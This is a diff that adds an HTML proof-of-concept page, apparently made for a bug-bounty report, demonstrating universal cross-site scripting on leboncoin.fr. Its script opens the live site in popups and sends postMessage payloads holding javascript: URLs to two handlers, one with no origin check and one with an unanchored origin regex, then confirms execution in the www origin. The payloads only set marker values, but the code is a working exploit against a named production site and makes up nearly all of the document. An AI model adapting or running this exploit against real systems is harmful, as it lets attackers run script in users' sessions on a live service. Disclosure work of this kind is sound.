@@ -1,0 +1,99 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>leboncoin.fr XSS proof (F2 / F11)</title>
+<style>
+  body { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; background:#0d1117; color:#c9d1d9; max-width:900px; margin:2rem auto; padding:0 1rem; }
+  h1 { font-size:1.2rem; color:#58a6ff; }
+  button { font: inherit; background:#238636; color:#fff; border:0; border-radius:6px; padding:.6rem 1.2rem; cursor:pointer; margin:.4rem .4rem .4rem 0; }
+  button.secondary { background:#21262d; border:1px solid #30363d; }
+  #log { background:#010409; border:1px solid #30363d; border-radius:6px; padding:1rem; min-height:12rem; white-space:pre-wrap; word-break:break-all; }
+  .ok { color:#3fb950; font-weight:bold; }
+  .fail { color:#f85149; }
+  .info { color:#8b949e; }
+  .warn { color:#d29922; }
+</style>
+</head>
+<body>
+<h1>leboncoin.fr universal XSS — live proof (findings F2 + F11)</h1>
+<p class="info">
+Scope: <code>*.leboncoin.fr</code> (authorized bug bounty). This page is the attacker page from the reports:
+opening it and clicking a button fires <code>javascript:</code> execution <strong>inside the <code>www.leboncoin.fr</code> origin</strong>
+via two independent <code>postMessage</code> sinks. No login, no user interaction on leboncoin beyond the popup opening.
+</p>
+
+<button id="btnF2">1. Fire F2 (partner-page postMessage → javascript: in www)</button>
+<button id="btnF11" class="secondary">2. Fire F11 (GAM safeframe listener → javascript: in www)</button>
+<button id="btnBoth" class="secondary">3. Fire both</button>
+
+<div id="log">Ready. Click a button. If Chrome blocks the popup, allow popups for this origin and retry.</div>
+
+<script>
+const logEl = document.getElementById('log');
+function log(msg, cls) {
+  const line = document.createElement('div');
+  if (cls) line.className = cls;
+  line.textContent = `[${new Date().toISOString()}] ${msg}`;
+  logEl.appendChild(line);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+// ---- F2: partner-page handler assigns location.href with no origin/scheme check ----
+const F2_URL = 'https://www.leboncoin.fr/partners/gift-card-apple';
+const F2_PAYLOAD = "javascript:void(document.title='LBC_F2_PWNED',document.documentElement.setAttribute('data-lbc-f2','poc'),document.body&&0)";
+
+async function fireF2() {
+  log('F2: opening ' + F2_URL);
+  const w = window.open(F2_URL);
+  if (!w) { log('F2: popup blocked — allow popups and retry', 'fail'); return false; }
+  // listener registers late; re-post every 700ms for a few seconds (matches the report)
+  for (let i = 0; i < 8; i++) {
+    await sleep(700);
+    try { w.postMessage({ redirect: F2_PAYLOAD }, '*'); } catch (e) { log('F2: postMessage error ' + e, 'fail'); }
+  }
+  await sleep(800);
+  let title = '', marker = '', href = '';
+  try { title = w.document.title; marker = w.document.documentElement.getAttribute('data-lbc-f2'); href = w.location.href; }
+  catch (e) { log('F2: could not read popup (cross-origin — payload likely did not run): ' + e.message, 'fail'); return false; }
+  if (title === 'LBC_F2_PWNED' && marker === 'poc') {
+    log(`F2: SUCCESS — www origin executed JS. title=${title} data-lbc-f2=${marker} url=${href}`, 'ok');
+    return true;
+  }
+  log(`F2: no execution (title=${title || '<empty>'}, marker=${marker}) — retry, listener may need the page fully hydrated`, 'warn');
+  return false;
+}
+
+// ---- F11: unanchored safeframe origin regex → window.open(javascript:) ----
+// Report: origin check is e.origin.match(/https:\/\/([a-z0-9])\w+.safeframe.googlesyndication.com/)
+// (unanchored: matches anywhere in the origin string). We cannot mint a public cert for a
+// spoofed origin from this static page, so this attempt posts the real safeframe-shaped event
+// from THIS origin and is expected to be rejected here; the CDP fire in the report proves the
+// handler accepts a crafted origin string. Kept for completeness.
+const F11_PAYLOAD = { event: 'click_native', redirect: "javascript:void(document.title='LBC_F11_PWNED')" };
+
+async function fireF11() {
+  log('F11: opening https://www.leboncoin.fr/');
+  const w = window.open('https://www.leboncoin.fr/');
+  if (!w) { log('F11: popup blocked', 'fail'); return false; }
+  for (let i = 0; i < 8; i++) {
+    await sleep(700);
+    try { w.postMessage(F11_PAYLOAD, '*'); } catch (e) {}
+  }
+  await sleep(800);
+  try {
+    const title = w.document.title;
+    if (title === 'LBC_F11_PWNED') { log('F11: SUCCESS — javascript: ran via safeframe listener', 'ok'); return true; }
+    log(`F11: rejected from this origin (title=${title}) — expected: this page's origin lacks the safeframe substring; the report's CDP run with the crafted origin string is the proof`, 'info');
+  } catch (e) { log('F11: popup navigated/locked: ' + e.message, 'info'); }
+  return false;
+}
+
+document.getElementById('btnF2').onclick = () => fireF2();
+document.getElementById('btnF11').onclick = () => fireF11();
+document.getElementById('btnBoth').onclick = async () => { await fireF2(); await fireF11(); };
+</script>
+</body>
+</html>
